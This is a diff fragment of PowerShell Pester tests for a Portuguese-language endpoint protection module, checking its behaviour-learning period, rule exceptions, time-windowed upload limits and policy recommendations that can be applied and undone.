+                $h = Join-Path (Get-MDRegistroFolder) ((Get-Date).ToString('yyyy-MM-dd') + '.jsonl'); $d = Join-Path (Get-MDRegistroFolder) ($q.ToString('yyyy-MM-dd') + '.jsonl')
+                if ($h -ne $d) { $ls = @([IO.File]::ReadAllLines($h)); [IO.File]::AppendAllText($d, $ls[-1] + "`r`n"); $r = @($ls | Select-Object -First ($ls.Count - 1)); if ($r) { [IO.File]::WriteAllLines($h, [string[]]$r) } else { Remove-Item $h } }
+            }
+        }
+    }
+    AfterAll { InModuleScope MaisDetect.Protect { $script:MDPerfil = $null; Remove-Item function:Perfil, function:Disparo -ErrorAction SilentlyContinue } }
+
+    It 'pronto só com 14 dias corridos e 10 ligada: <N> e <L> = <P>' -ForEach @(@{ N = 13; L = 13; P = $false }, @{ N = 14; L = 9; P = $false }, @{ N = 14; L = 10; P = $true }) {
+        InModuleScope MaisDetect.Protect -Parameters @{ N = $N; L = $L; P = $P } { Perfil $N $L; (Get-MDLearningStatus).Pronto | Should -Be $P }
+    }
+    It 'regra crítica nos 14 dias deixa o aprendizado sujo; só registro não' {
+        InModuleScope MaisDetect.Protect {
+            Perfil 20 14; Disparo 14 '' 2 3 'Só registrou'; (Get-MDLearningStatus).Sujo | Should -BeFalse
+            Write-MDRegistro -Tipo 'Ransomware' -Regra 21 -Mensagem 'x'; (Get-MDLearningStatus).Sujo | Should -BeFalse; Disparo 14 '' 2; $s = Get-MDLearningStatus; $s.Sujo | Should -BeTrue; $s.Motivo | Should -Match 'regra 14'
+        }
+    }
+    It 'grava, relê, limita e recomeça se o arquivo quebrar' {
+        InModuleScope MaisDetect.Protect {
+            Add-MDBehaviorSample -Tipo Programa -Caminho 'C:\A\a.exe' -Quando (Get-Date).AddDays(-1); Add-MDBehaviorSample -Tipo Internet -Caminho 'c:\a\A.exe'
+            Add-MDBehaviorSample -Tipo Logon -Conta 'EMPRESA\Maria' -Ip '10.0.0.7' -Quando ([datetime]'2025-12-22 08:30'); Add-MDBehaviorSample -Tipo Logon -Conta 'PC01$' -Ip '10.0.0.7'
+            Add-MDBehaviorSample -Tipo Envio -Caminho 'C:\A\a.exe' -Bytes 5GB
+            Save-MDBehaviorProfile -Agora; $s = Read-MDBehaviorProfile
+            $s.Programas.Count | Should -Be 1; $s.Programas['c:\a\a.exe'].Dias | Should -Be 2; $s.Programas['c:\a\a.exe'].Internet | Should -BeTrue
+            $s.Contas.Count | Should -Be 1; $s.Contas['maria'].Horas[8] | Should -Be 1; $s.Contas['maria'].DiasSemana[1] | Should -Be 1; $s.Contas['maria'].Origens.ContainsKey('10.0.0.7') | Should -BeTrue
+            ($s.Envio['c:\a\a.exe'].Dias.Values | ForEach-Object { $_ } | Measure-Object -Maximum).Maximum | Should -Be 5GB
+            $t = @{ a = @{ Ultimo = '2025-01-01' }; b = @{ Ultimo = '2025-02-01' }; c = @{ Ultimo = '2025-03-01' } }; Limit-MDBehaviorTable $t 2; $t.ContainsKey('a') | Should -BeFalse; $t.Count | Should -Be 2
+            '{quebrado' | Set-Content (Join-Path (Get-MDRegistroFolder) 'comportamento.json'); (Read-MDBehaviorProfile).Programas.Count | Should -Be 0
+        }
+    }
+    It 'liberação exata cala a regra; outro alvo e regra crítica não' {
+        InModuleScope MaisDetect.Protect {
+            Mock Suspend-MDProcess { [pscustomobject]@{ Id = 'abc' } }
+            $x = Add-MDRuleException -Regra 37 -Alvo 'linha|a|1' -Rotulo 'script do backup'; $pol = Import-MDPolicy; $e = New-MDRuleState
+            Invoke-MDRuleHit -Regra 37 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 -Alvo 'linha|a|1' | Should -Be ''
+            Invoke-MDRuleHit -Regra 37 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 -Alvo 'linha|a|1' | Should -Be ''
+            Should -Invoke Suspend-MDProcess -Times 0
+            @((Get-MDRegistro).Itens | Where-Object Acao -eq 'Liberado').Count | Should -Be 1
+            (Read-MDExceptionUse).ContainsKey($x.Id) | Should -BeTrue
+            Invoke-MDRuleHit -Regra 37 -Policy $pol -Estado $e -Texto 'x' -ProcessId 999 -Alvo 'linha|a|2' | Should -Be 'Pausou o programa'
+            { Add-MDRuleException -Regra 24 -Alvo 'a' } | Should -Throw
+            Set-MDRule -Estagios @{ 12 = 'Ativado' } -Confirm:$false | Out-Null
+            @((Import-MDPolicy).Regras.Excecoes).Count | Should -Be 1
+            Remove-MDRuleException -Id $x.Id | Out-Null; @((Import-MDPolicy).Regras.Excecoes | Where-Object { $_ }).Count | Should -Be 0
+        }
+    }
+    It 'limite de envio vale só no horário, mesmo passando da meia-noite' {
+        InModuleScope MaisDetect.Protect {
+            Set-MDUploadLimit -Caminho 'C:\B\bkp.exe' -Bytes 8GB -De 22 -Ate 6 | Out-Null; $pol = Import-MDPolicy
+            Get-MDUploadLimit -Caminho 'c:\b\BKP.exe' -Policy $pol -Quando ([datetime]'2025-12-28 02:00') | Should -Be 8GB
+            Get-MDUploadLimit -Caminho 'C:\B\bkp.exe' -Policy $pol -Quando ([datetime]'2025-12-28 14:00') | Should -Be 0
+            Mock Get-MDUploadLimit { 8GB }
+            Invoke-MDNetworkFinding -Achado @('envio', '10', 'C:\B\bkp.exe', '203.0.113.5', [string]5GB, '1') -Policy $pol -Estado (New-MDRuleState) | Should -Be ''
+            Mock Get-MDUploadLimit { 0 }
+            Invoke-MDNetworkFinding -Achado @('envio', '10', 'C:\B\bkp.exe', '203.0.113.5', [string]5GB, '1') -Policy $pol -Estado (New-MDRuleState) | Should -Be 'Só observou'
+            { Set-MDUploadLimit -Caminho 'C:\B\b.exe' -Bytes 90GB -De 1 -Ate 2 } | Should -Throw
+        }
+    }
+    It 'janela do relógio' {
+        InModuleScope MaisDetect.Protect { (Get-MDHourWindow @(23, 0, 1)) -join ',' | Should -Be '23,3'; (Get-MDHourWindow @(2)) -join ',' | Should -Be '2,1'; (Get-MDHourWindow @(8, 10)) -join ',' | Should -Be '8,3' }
+    }
+    It 'libera o que se repete em dias diferentes; não o de um dia só nem o crítico' {
+        InModuleScope MaisDetect.Protect {
+            Perfil 20 14
+            1..10 | ForEach-Object { Disparo 37 'linha|backup' $_; Disparo 37 'linha|backup' $_ 4 }; 1..12 | ForEach-Object { Disparo 49 'linha|hoje' 1 }
+            $r = @(Update-MDRecommendation | Where-Object Tipo -eq 'liberar'); $r.Count | Should -Be 1; $r[0].Alvo | Should -Be 'linha|backup'; $r[0].Vezes | Should -Be 20; $r[0].Afrouxa | Should -BeTrue
+            @((Import-MDPolicy).Regras.Excecoes | Where-Object { $_ }).Count | Should -Be 0
+            1..6 | ForEach-Object { Disparo 14 'prog|x' $_ }
+            $r = @(Update-MDRecommendation); @($r | Where-Object Tipo -eq 'liberar').Count | Should -Be 0; @($r | Where-Object Tipo -eq 'ativar').Count | Should -BeGreaterThan 0
+            @($r | Where-Object Regra -eq 49).Count | Should -Be 0
+        }
+    }
+    It 'antes dos 14 dias não sugere nada, e nunca mais de 10' {
+        InModuleScope MaisDetect.Protect { Perfil 5 5; @(Update-MDRecommendation).Count | Should -Be 0; Perfil 20 14; @(Update-MDRecommendation).Count | Should -Be 10 }
+    }
+    It 'aplicar e desfazer devolvem a política idêntica: <T>' -ForEach @(@{ T = 'liberar' }, @{ T = 'ativar' }, @{ T = 'limite' }, @{ T = 'retirar' }) {
+        InModuleScope MaisDetect.Protect -Parameters @{ T = $T } {
+            Perfil 20 14
+            if ($T -eq 'liberar') { 1..6 | ForEach-Object { Disparo 37 'linha|backup' $_ } }
+            if ($T -eq 'limite') {
+                1..6 | ForEach-Object { Disparo 39 'envio|C:\B\bkp.exe' $_ 23; Add-MDBehaviorSample -Tipo Envio -Caminho 'C:\B\bkp.exe' -Bytes 4GB -Quando (Get-Date).Date.AddDays(-$_).AddHours(23) }; Save-MDBehaviorProfile -Agora
+            }
+            if ($T -eq 'retirar') { Add-MDRuleException -Regra 37 -Alvo 'linha|v' -Rotulo 'v' | Out-Null; $p = Import-MDPolicy; $p.Regras.Excecoes[0].Em = (Get-Date).AddDays(-90).ToString('o'); Save-MDPolicyObject $p | Out-Null }
+            else { Save-MDPolicyObject (Import-MDPolicy) | Out-Null }
+            [void](Update-MDRecommendation)
+            $i = @(Get-MDRecommendation | Where-Object Tipo -eq $T)[0]; $i | Should -Not -BeNullOrEmpty
+            if ($T -eq 'limite') { $i.Dados.Bytes | Should -Be 6GB; $i.Dados.De | Should -Be 22; $i.Dados.Ate | Should -Be 1 }
+            Test-MDRecommendationLowering -Id $i.Id -Acao Aplicar | Should -Be ($T -in 'liberar', 'limite')
+            $f = { $x = (Import-MDPolicy).Regras; $x.Excecoes = @($x.Excecoes | Where-Object { $_ }); $x.Limites = @($x.Limites | Where-Object { $_ }); $x | ConvertTo-Json -Depth 6 }
+            $antes = & $f
+            (Set-MDRecommendation -Id $i.Id -Acao Aplicar -Usuario 'painel').Estado | Should -Be 'Aplicada'
+            & $f | Should -Not -Be $antes
+            { Set-MDRecommendation -Id $i.Id -Acao Aplicar } | Should -Throw
+            [void](Update-MDRecommendation); @(Get-MDRecommendation -Id $i.Id)[0].Estado | Should -Be 'Aplicada'
+            (Set-MDRecommendation -Id $i.Id -Acao Desfazer -Usuario 'painel').Estado | Should -Be 'Desfeita'
+            if ($T -eq 'ativar') { Get-MDRuleStage -Id $i.Regra -Policy (Import-MDPolicy) | Should -Be 'Observar' } else { & $f | Should -Be $antes }
+            @((Get-MDRegistro -Tipo 'Configuração').Itens | Where-Object Mensagem -like 'Recomendação aplicada*').Count | Should -Be 1
+        }
+    }
+    It 'ignorada não volta no dia seguinte, volta se dobrar; situação que mudou recusa' {
+        InModuleScope MaisDetect.Protect {
+            Perfil 20 14; 1..5 | ForEach-Object { Disparo 37 'linha|b' $_ }; [void](Update-MDRecommendation)
+            $id = @(Get-MDRecommendation | Where-Object Tipo -eq 'liberar')[0].Id
+            [void](Set-MDRecommendation -Id $id -Acao Ignorar); [void](Update-MDRecommendation); (Get-MDRecommendation -Id $id).Estado | Should -Be 'Ignorada'
+            1..5 | ForEach-Object { Disparo 37 'linha|b' $_ 5 }; [void](Update-MDRecommendation); (Get-MDRecommendation -Id $id).Estado | Should -Be 'Nova'
+            Disparo 15 '' 0; { Set-MDRecommendation -Id $id -Acao Aplicar } | Should -Throw '*mudou*'
+            @((Import-MDPolicy).Regras.Excecoes | Where-Object { $_ }).Count | Should -Be 0
         }
     }
 }
